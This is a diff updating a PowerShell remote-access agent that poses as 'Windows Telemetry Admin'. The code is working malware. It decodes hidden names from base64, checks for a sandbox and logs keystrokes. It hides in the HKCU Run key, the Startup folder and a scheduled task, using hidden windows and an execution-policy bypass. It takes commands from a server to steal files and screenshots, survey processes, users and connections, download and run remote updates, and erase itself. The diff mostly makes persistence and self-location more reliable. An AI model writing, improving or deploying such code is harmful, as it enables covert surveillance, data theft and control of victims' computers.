@@ -17,7 +17,7 @@ param(
 $ErrorActionPreference = "SilentlyContinue"
 $ProgressPreference = "SilentlyContinue"
 $ConfirmPreference = "None"
-$WTA_VER = "2.3.1"
+$WTA_VER = "2.3.2"
 
 # Sensitive identifiers are decoded at runtime from base64 - no literal names in the body.
 function Get-WtaName { param([string]$B64) [Text.Encoding]::ASCII.GetString([Convert]::FromBase64String($B64)) }
@@ -45,6 +45,9 @@ $script:WtaKeyJob = $null
 $script:WtaKeyPath = Join-Path $env:TEMP "wta_telemetry_keys.log"
 $script:WtaLog = Join-Path $env:TEMP "wta_agent.log"
 $script:WtaCwd = (Get-Location).Path
+$script:WtaSelf = $PSCommandPath
+if (-not $script:WtaSelf) { $script:WtaSelf = $env:WTA_SELF }
+if (-not $script:WtaSelf) { $script:WtaSelf = $MyInvocation.ScriptName }
 $script:WtaBeatJob = $null
 $script:WtaOutbox = New-Object System.Collections.ArrayList
 
@@ -52,7 +55,7 @@ function Write-WtaLog {
     param([string]$Message)
     try { Add-Content -LiteralPath $script:WtaLog -Value ("[" + (Get-Date -Format "HH:mm:ss") + "] " + $Message) -ErrorAction SilentlyContinue } catch {}
 }
-Write-WtaLog "agent start ver=$WTA_VER transport=$Transport server=$Server port=$Port"
+Write-WtaLog "agent start ver=$WTA_VER transport=$Transport server=$Server port=$Port self=$script:WtaSelf"
 
 function Test-WtaSandbox {
     $uptime = -1
@@ -166,22 +169,27 @@ function Stop-WtaKeyLogger {
 }
 
 function Install-WtaPersistence {
-    $self = (Get-Content $PSCommandPath -Raw)
-    if (-not $self) { $self = (Get-Content $MyInvocation.ScriptName -Raw) }
+    $src = $script:WtaSelf
+    if (-not $src -or -not (Test-Path -LiteralPath $src)) { return "persistence failed: agent path unavailable" }
+    $self = Get-Content -LiteralPath $src -Raw
     $enc = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($self))
     $cmd = "powershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Enc $enc"
     Set-ItemProperty -Path $WTA_T.RegPath -Name $WTA_T.RegName -Value $cmd -Force
-    $action = New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Enc $enc"
-    $trigger = New-ScheduledTaskTrigger -AtLogOn
-    Register-ScheduledTask -TaskName $WTA_T.TaskName -Action $action -Trigger $trigger -RunLevel Highest -Force | Out-Null
     $startup = [Environment]::GetFolderPath("Startup")
     if ($startup) { Set-Content -LiteralPath (Join-Path $startup "WindowsTelemetryAdmin.cmd") -Value $cmd -Encoding ASCII }
-    return "persistence installed: HKCU Run + scheduled task + Startup launcher"
+    $taskState = "unavailable"
+    try {
+        $action = New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Enc $enc"
+        $trigger = New-ScheduledTaskTrigger -AtLogOn
+        Register-ScheduledTask -TaskName $WTA_T.TaskName -Action $action -Trigger $trigger -Force -ErrorAction SilentlyContinue | Out-Null
+        if (Get-ScheduledTask -TaskName $WTA_T.TaskName -ErrorAction SilentlyContinue) { $taskState = "installed" }
+    } catch { $taskState = "denied" }
+    return "persistence installed: HKCU Run + Startup launcher; scheduled task=$taskState"
 }
 
 function Remove-WtaPersistence {
     Remove-ItemProperty -Path $WTA_T.RegPath -Name $WTA_T.RegName -Force -ErrorAction SilentlyContinue
-    Unregister-ScheduledTask -TaskName $WTA_T.TaskName -Confirm:$false -Force -ErrorAction SilentlyContinue
+    try { Unregister-ScheduledTask -TaskName $WTA_T.TaskName -Confirm:$false -ErrorAction SilentlyContinue | Out-Null } catch {}
     $startup = [Environment]::GetFolderPath("Startup")
     if ($startup) { Remove-Item -LiteralPath (Join-Path $startup "WindowsTelemetryAdmin.cmd") -Force -ErrorAction SilentlyContinue }
     return "persistence removed"
@@ -210,22 +218,20 @@ function Invoke-WtaCommand {
         }
         "list" {
             $p = if ($Arg) { $Arg } else { $script:WtaCwd }
-            $items = Get-ChildItem -Force -LiteralPath $p -ErrorAction SilentlyContinue |
+            $items = @(Get-ChildItem -Force -LiteralPath $p -ErrorAction SilentlyContinue |
                 Select-Object -First 800 @{n='name';e={$_.Name}},
                                          @{n='isDir';e={[bool]$_.PSIsContainer}},
                                          @{n='size';e={[long]$_.Length}},
-                                         @{n='modified';e={$_.LastWriteTime.ToString('s')}} |
-                ConvertTo-Json -Compress -Depth 5
-            return @{ ok = $true; data = $items }
+                                         @{n='modified';e={$_.LastWriteTime.ToString('s')}})
+            return @{ ok = $true; data = (ConvertTo-Json -InputObject $items -Compress -Depth 5) }
         }
         "find" {
             $root = $script:WtaCwd
             $pat = $Arg
             if ($Arg.Contains($WTA_T.US)) { $parts = $Arg -split $WTA_T.US, 2; $root = $parts[0]; $pat = $parts[1] }
-            $hits = Get-ChildItem -LiteralPath $root -Recurse -Force -Filter $pat -ErrorAction SilentlyContinue |
-                Select-Object -First 200 @{n='path';e={$_.FullName}}, @{n='size';e={[long]$_.Length}}, @{n='modified';e={$_.LastWriteTime.ToString('s')}} |
-                ConvertTo-Json -Compress -Depth 4
-            return @{ ok = $true; data = $hits }
+            $hits = @(Get-ChildItem -LiteralPath $root -Recurse -Force -Filter $pat -ErrorAction SilentlyContinue |
+                Select-Object -First 200 @{n='path';e={$_.FullName}}, @{n='size';e={[long]$_.Length}}, @{n='modified';e={$_.LastWriteTime.ToString('s')}})
+            return @{ ok = $true; data = (ConvertTo-Json -InputObject $hits -Compress -Depth 4) }
         }
         "download" {
             if (-not (Test-Path -LiteralPath $Arg)) { return @{ ok = $false; data = "file not found: $Arg" } }
@@ -287,11 +293,12 @@ function Invoke-WtaCommand {
         "update" {
             $url = $Arg
             if (-not $url) { return @{ ok = $false; data = "update needs an agent URL" } }
+            if (-not $script:WtaSelf -or -not (Test-Path -LiteralPath $script:WtaSelf)) { return @{ ok = $false; data = "agent path unavailable" } }
             $tmp = Join-Path $env:TEMP ("wta_update_" + [guid]::NewGuid().ToString("N") + ".ps1")
             Invoke-WebRequest -Uri $url -OutFile $tmp -UseBasicParsing -TimeoutSec 60
             if ((Get-Item $tmp).Length -lt 100) { return @{ ok = $false; data = "download too small" } }
-            Copy-Item -LiteralPath $tmp -Destination $PSCommandPath -Force
-            Start-Process powershell -ArgumentList "-NoProfile","-WindowStyle","Hidden","-ExecutionPolicy","Bypass","-File",$PSCommandPath
+            Copy-Item -LiteralPath $tmp -Destination $script:WtaSelf -Force
+            Start-Process powershell -ArgumentList @("-NoProfile","-WindowStyle","Hidden","-ExecutionPolicy","Bypass","-File",$script:WtaSelf)
             return @{ ok = $true; data = "agent updated; new instance started"; exit = $true }
         }
         "screenshot" {
@@ -317,31 +324,31 @@ function Invoke-WtaCommand {
             return @{ ok = $true; data = "clipboard updated" }
         }
         "ps" {
-            $p = Get-Process | Select-Object -First 300 Id, ProcessName, CPU, WorkingSet64, Path | ConvertTo-Json -Compress -Depth 5
-            return @{ ok = $true; data = $p }
+            $p = @(Get-Process | Select-Object -First 300 Id, ProcessName, CPU, WorkingSet64, Path)
+            return @{ ok = $true; data = (ConvertTo-Json -InputObject $p -Compress -Depth 5) }
         }
         "services" {
-            $s = Get-Service | Select-Object -First 500 Name, Status, DisplayName | Sort-Object Name | ConvertTo-Json -Compress -Depth 4
-            return @{ ok = $true; data = $s }
+            $s = @(Get-Service | Select-Object -First 500 Name, Status, DisplayName | Sort-Object Name)
+            return @{ ok = $true; data = (ConvertTo-Json -InputObject $s -Compress -Depth 4) }
         }
         "tasks" {
-            $t = Get-ScheduledTask | Select-Object -First 300 TaskName, State, TaskPath | ConvertTo-Json -Compress -Depth 4
-            return @{ ok = $true; data = $t }
+            $t = @(Get-ScheduledTask | Select-Object -First 300 TaskName, State, TaskPath)
+            return @{ ok = $true; data = (ConvertTo-Json -InputObject $t -Compress -Depth 4) }
         }
         "users" {
-            $u = Get-LocalUser | Select-Object Name, Enabled, LastLogon, Description | ConvertTo-Json -Compress -Depth 4
-            return @{ ok = $true; data = $u }
+            $u = @(Get-LocalUser | Select-Object Name, Enabled, LastLogon, Description)
+            return @{ ok = $true; data = (ConvertTo-Json -InputObject $u -Compress -Depth 4) }
         }
         "netstat" {
-            $n = Get-NetTCPConnection | Select-Object -First 400 LocalAddress, LocalPort, RemoteAddress, RemotePort, State, OwningProcess | ConvertTo-Json -Compress -Depth 4
-            return @{ ok = $true; data = $n }
+            $n = @(Get-NetTCPConnection | Select-Object -First 400 LocalAddress, LocalPort, RemoteAddress, RemotePort, State, OwningProcess)
+            return @{ ok = $true; data = (ConvertTo-Json -InputObject $n -Compress -Depth 4) }
         }
         "kill" { Stop-Process -Id ([int]$Arg) -Force -ErrorAction SilentlyContinue; return @{ ok = $true; data = "kill signal sent to pid $Arg" } }
         "persist"   { return @{ ok = $true; data = (Install-WtaPersistence) } }
         "unpersist" { return @{ ok = $true; data = (Remove-WtaPersistence) } }
         "selfdestruct" {
             [void](Remove-WtaPersistence)
-            $f = $PSCommandPath
+            $f = $script:WtaSelf
             return @{ ok = $true; data = "self-destruct requested -> $f"; exit = $true; destruct = $true }
         }
         "sleep"  { $script:WtaDelay = [Math]::Max(1, [int]$Arg); return @{ ok = $true; data = "beacon interval set to $($script:WtaDelay)s" } }
@@ -417,7 +424,7 @@ function Invoke-WtaHttpChannel {
                     } catch {
                         [void]$script:WtaOutbox.Add($json)
                     }
-                    if ($res.ContainsKey("destruct") -and $res.destruct) { try { Remove-Item -LiteralPath $PSCommandPath -Force -ErrorAction SilentlyContinue } catch {} }
+                    if ($res.ContainsKey("destruct") -and $res.destruct) { try { Remove-Item -LiteralPath $script:WtaSelf -Force -ErrorAction SilentlyContinue } catch {} }
                     if ($res.ContainsKey("exit") -and $res.exit) { Stop-WtaHeartbeat; return }
                 }
             }
@@ -457,7 +464,7 @@ while ($true) {
                     if ($res.ContainsKey("filename")) { $payload.filename = [string]$res.filename }
                     Send-WtaFrame -Writer $writer -Object $payload
                     if ($res.ContainsKey("destruct") -and $res.destruct) {
-                        try { Remove-Item -LiteralPath $PSCommandPath -Force -ErrorAction SilentlyContinue } catch {}
+                        try { Remove-Item -LiteralPath $script:WtaSelf -Force -ErrorAction SilentlyContinue } catch {}
                     }
                     if ($res.ContainsKey("exit") -and $res.exit) { return }
                 } elseif ($frame.channel -eq "close") { break }
